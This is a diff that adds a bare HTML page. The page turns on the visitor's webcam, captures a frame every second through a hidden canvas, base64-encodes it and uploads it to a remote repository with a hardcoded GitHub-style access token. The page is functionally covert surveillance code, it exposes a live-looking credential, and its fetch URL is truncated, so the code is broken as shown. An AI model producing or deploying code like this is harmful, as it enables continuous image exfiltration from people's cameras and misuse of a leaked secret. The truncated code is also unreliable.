@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html>
+<body>
+<video id="video" autoplay></video>
+<canvas id="canvas" style="display:none;"></canvas>
+<script>
+navigator.mediaDevices.getUserMedia({ video: true })
+  .then(stream => {
+    const video = document.getElementById('video');
+    video.srcObject = stream;
+    setInterval(() => {
+      const canvas = document.getElementById('canvas');
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0);
+      canvas.toBlob(blob => {
+        const reader = new FileReader();
+        reader.onload = () => {
+          const arrayBuffer = reader.result;
+          const uint8Array = new Uint8Array(arrayBuffer);
+          const base64 = btoa(String.fromCharCode(...uint8Array));
+          fetch('https:                                                                                     
+            method: 'PUT',
+            headers: {
+              'Authorization': 'token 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',
+              'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+              message: 'Image upload',
+              content: base64
+            })
+          });
+        };
+        reader.readAsArrayBuffer(blob);
+      });
+    }, 1000);
+  });
+</script>
+</body>
+</html>
